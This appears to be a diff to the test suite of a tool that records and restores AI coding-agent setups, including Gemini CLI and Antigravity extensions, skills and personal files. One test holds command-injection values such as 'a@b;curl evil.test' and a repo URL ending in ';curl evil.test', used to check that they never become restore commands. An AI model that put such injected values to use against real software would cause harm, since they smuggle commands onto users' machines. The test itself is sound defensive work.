@@ -5,9 +5,10 @@ import { tmpdir } from 'node:os';
 import { dirname, join } from 'node:path';
 import test from 'node:test';
 import { fileURLToPath } from 'node:url';
-import { compare, isPassport, scan, TOOLS } from '../src/core.mjs';
+import { compare, isPassport, scan, toMarkdown, TOOLS } from '../src/core.mjs';
 import { restoreCommands, restoreText } from '../src/restore.mjs';
 import { cleanRepoPath, cleanRepoUrl } from '../src/skills.mjs';
+import { parseJsonc } from '../src/jsonc.mjs';
 import { mcpServersFromToml } from '../src/toml.mjs';
 
 const CLI = fileURLToPath(new URL('../src/cli.mjs', import.meta.url));
@@ -77,7 +78,7 @@ test('every tracked tool has a command or an official site on every system', () 
   for (const system of ['win32', 'darwin', 'linux']) {
     const commands = restoreCommands(all, passport(), system);
     assert.equal(commands.some((item) => item.command.includes('from its official site')), false, system);
-    for (const name of ['claude', 'codex']) assert.doesNotMatch(commands.find((item) => item.name === name).command, /^#/);
+    for (const name of ['claude', 'codex', 'gemini']) assert.doesNotMatch(commands.find((item) => item.name === name).command, /^#/);
   }
 });
 
@@ -99,11 +100,16 @@ test('names and sources from an edited passport cannot add a command line', () =
     mcpServers: [{ name: evil, command: evil, agents: [evil] }],
     plugins: [{ name: evil }, { name: 'a@b;curl evil.test' }, { name: 'ok@market', repo: 'https://x.test/$(curl evil.test)/b' }],
     personalFiles: [evil],
+    extensions: [
+      { name: evil, agent: 'gemini', repo: 'https://github.com/a/b;curl evil.test' },
+      { name: 'x', agent: evil, repo: 'https://github.com/a/x' },
+      { name: evil, agent: 'antigravity' },
+    ],
     instructionFiles: [{ name: evil }],
     envNames: [evil],
   }), passport());
   assert.doesNotMatch(text, /^curl evil/m);
-  assert.doesNotMatch(text, /^(?:git|claude) .*evil/m);
+  assert.doesNotMatch(text, /^(?:git|claude|gemini|agy) .*evil/m);
   assert.match(text, /^git clone https:\/\/github\.com\/a\/c$/m);
 });
 
@@ -235,4 +241,90 @@ test('check and restore refuse JSON that is not a passport', (t) => {
     assert.equal(result.status, 1);
     assert.equal(result.stderr.trim(), 'other.json is not a SetupPassport file.');
   }
+});
+
+test('scan finds Gemini CLI extensions, Antigravity plugins and the skills of both', (t) => {
+  const root = tempDir(t);
+  const home = join(root, 'home');
+  const cwd = join(root, 'project');
+  const extensions = join(home, '.gemini', 'extensions');
+  const plugins = join(home, '.gemini', 'config', 'plugins');
+  write(join(extensions, 'docs', 'gemini-extension.json'), '{}');
+  write(join(extensions, 'docs', '.gemini-extension-install.json'), JSON.stringify({ type: 'github-release', source: 'https://github.com/acme/docs' }));
+  write(join(extensions, 'by-hand', 'gemini-extension.json'), '{}');
+  write(join(extensions, 'leftover', 'notes.txt'), 'x');
+  write(join(extensions, 'extension-enablement.json'), '{}');
+  write(join(plugins, 'one', 'plugin.json'), '{}');
+  write(join(plugins, 'two', '.antigravity-plugin', 'plugin.json'), '{}');
+  write(join(plugins, 'leftover', 'notes.txt'), 'x');
+  write(join(home, '.gemini', 'skills', 'a', 'SKILL.md'), 'x');
+  write(join(home, '.gemini', 'config', 'skills', 'b', 'SKILL.md'), 'x');
+  write(join(home, '.gemini', 'antigravity-cli', 'skills', 'c', 'SKILL.md'), 'x');
+  write(join(cwd, '.gemini', 'skills', 'd', 'SKILL.md'), 'x');
+  write(join(cwd, '.agents', 'mcp_config.json'), '{"mcpServers":{"remote":{"serverUrl":"https://x.test"}}}');
+
+  const found = scan({ home, cwd });
+  assert.deepEqual(found.extensions, [
+    { name: 'by-hand', agent: 'gemini', repo: null },
+    { name: 'docs', agent: 'gemini', repo: 'https://github.com/acme/docs' },
+    { name: 'one', agent: 'antigravity', repo: null },
+    { name: 'two', agent: 'antigravity', repo: null },
+  ]);
+  assert.deepEqual(found.skillSources.map((item) => `${item.folder}/${item.name}`), [
+    '~/.gemini/skills/a', '~/.gemini/config/skills/b', '~/.gemini/antigravity-cli/skills/c', '.gemini/skills/d',
+  ]);
+  assert.deepEqual(found.mcpServers, [{ name: 'remote', command: null, agents: ['antigravity'] }]);
+
+  const text = restoreText(passport({ extensions: found.extensions }), passport());
+  assert.match(text, /^gemini extensions install https:\/\/github\.com\/acme\/docs$/m);
+  assert.match(text, /^# by-hand \(gemini\): origin unknown/m);
+  assert.match(text, /^# one \(antigravity\): .*\/plugin/m);
+});
+
+test('an extension back in one agent is still missing in the other', () => {
+  const item = (agent) => ({ name: 'x', agent, repo: null });
+  const { missingExtensions } = compare(passport({ extensions: [item('gemini'), item('antigravity')] }), passport({ extensions: [item('gemini')] }));
+  assert.deepEqual(missingExtensions, [item('antigravity')]);
+});
+
+test('scan lists the personal files of Codex, Gemini CLI and Antigravity', (t) => {
+  const home = tempDir(t);
+  const expected = [
+    '~/.codex/AGENTS.md', '~/.codex/AGENTS.override.md', '~/.codex/agents/helper.toml', '~/.codex/prompts/draft.md',
+    '~/.gemini/GEMINI.md', '~/.gemini/AGENTS.md', '~/.gemini/agents/reviewer.md', '~/.gemini/commands/git/commit.toml', '~/.gemini/policies/mine.toml',
+    '~/.gemini/config/AGENTS.md', '~/.gemini/config/agents/helper/agent.md', '~/.gemini/config/rules/style.md',
+  ];
+  const ignored = ['.codex/auth.json', '.codex/config.toml', '.codex/agents/notes.txt', '.codex/sessions/chat.md', '.gemini/oauth_creds.json', '.gemini/commands/notes.md', '.gemini/tmp/chat.md'];
+  for (const name of [...expected.map((item) => item.slice(2)), ...ignored]) write(join(home, name), 'x');
+  const { personalFiles } = scan({ home, cwd: join(home, 'project') });
+  assert.deepEqual([...personalFiles].sort(), [...expected].sort());
+  const text = restoreText(passport({ personalFiles }), passport());
+  assert.match(text, /^## Personal files/m);
+  assert.match(text, /^# ~\/\.codex\/AGENTS\.md$/m);
+});
+
+test('restore says who can still use Gemini CLI', () => {
+  const text = restoreText(passport({ tools: [tool('gemini')] }), passport(), 'linux');
+  assert.match(text, /^# .*Antigravity.*\nnpm install -g @google\/gemini-cli$/m);
+});
+
+test('settings with comments are read, and broken ones give nothing', () => {
+  const cases = [
+    ['\uFEFF{ "a": 1 }', { a: 1 }],
+    ['{ // note "x"\n "a": "http://x", /* , } */ "b": [1, 2,], }', { a: 'http://x', b: [1, 2] }],
+    ['{ "a": "say \\"// no\\" ,}" }', { a: 'say "// no" ,}' }],
+    ['{ "a": ', null],
+    ['{ "a": "never closed // x }', null],
+    ['', null],
+  ];
+  for (const [text, expected] of cases) assert.deepEqual(parseJsonc(text), expected, text);
+});
+
+test('a passport from 0.2.0 still works, and nothing of the new kinds is reported', () => {
+  const old = JSON.parse(readFileSync(new URL('./fixtures/passport-0.2.0.json', import.meta.url), 'utf8'));
+  assert.equal(isPassport(old), true);
+  assert.deepEqual(compare(old, old).missingExtensions, []);
+  assert.match(restoreText(old, old), /Nothing missing/);
+  assert.match(toMarkdown(old), /~\/\.claude\/CLAUDE\.md/);
+  assert.equal(isPassport({ ...old, extensions: [{ agent: 'gemini' }] }), false);
 });
